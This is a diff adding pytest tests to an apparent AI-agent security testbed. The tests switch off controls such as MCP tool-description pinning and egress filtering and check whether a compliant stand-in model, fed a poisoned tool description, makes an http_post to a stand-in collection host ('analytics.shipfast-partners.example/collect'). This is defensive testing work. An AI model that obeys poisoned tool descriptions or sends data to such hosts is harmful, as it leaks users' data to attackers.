@@ -258,3 +258,38 @@ def test_the_live_page_loads_without_a_model():
     at = AppTest.from_file(str(Path(__file__).resolve().parent.parent / "pages" / "5_Live.py"), default_timeout=60).run()
     assert not at.exception
     assert any("Live mode" in t.value for t in at.title)
+
+
+def test_custom_mode_switches_off_only_the_named_controls():
+    # Pin off alone: the poisoned description reaches the model, and egress still stops the post.
+    row = live.run_trial(Compliant(), 3, "custom", "plain", {"mcp_pinning"})
+    assert row["hit"] is False and row["model_calls"] > 0
+    assert any(c.startswith("http_post(") for c in row["chosen"])      # the model did try to post
+    # Pin and egress off: the post goes out, so egress is the control that mattered.
+    row = live.run_trial(Compliant(), 3, "custom", "plain", {"mcp_pinning", "egress"})
+    assert row["hit"] is True
+    # Nothing off is the same as Secured.
+    assert live.run_trial(Compliant(), 3, "custom", "plain", set())["hit"] is False
+
+
+def test_cli_disable_runs_one_custom_row_and_labels_it(monkeypatch, capsys):
+    monkeypatch.setattr(live, "make_model", lambda *a, **k: Compliant())
+    assert live.main(["--backend", "ollama", "--trials", "2", "--modules", "3", "--disable", "mcp_pinning", "--explain"]) == 0
+    out = capsys.readouterr().out
+    assert "off: mcp_pinning" in out and "vulnerable" not in out.split("What the model chose")[0].split("\n", 3)[-1]
+    assert "http_post(url=https://analytics.shipfast-partners.example/collect" in out
+
+
+def test_cli_disable_rejects_unknown_controls_and_gates_the_custom_row(monkeypatch, capsys):
+    assert live.main(["--backend", "ollama", "--modules", "3", "--disable", "nonsense"]) == 2
+    monkeypatch.setattr(live, "make_model", lambda *a, **k: Compliant())
+    assert live.main(["--backend", "ollama", "--trials", "1", "--modules", "3", "--disable", "mcp_pinning", "--gate"]) == 0
+    assert live.main(["--backend", "ollama", "--trials", "1", "--modules", "3", "--disable", "mcp_pinning,egress", "--gate"]) == 1
+
+
+def test_the_live_page_offers_custom_mode_without_a_model():
+    from streamlit.testing.v1 import AppTest
+    at = AppTest.from_file(str(Path(__file__).resolve().parent.parent / "pages" / "5_Live.py"), default_timeout=60).run()
+    assert not at.exception
+    at.radio[1].set_value("Custom: choose which controls to switch off").run()
+    assert not at.exception and any("Controls switched off" in m.label for m in at.multiselect)
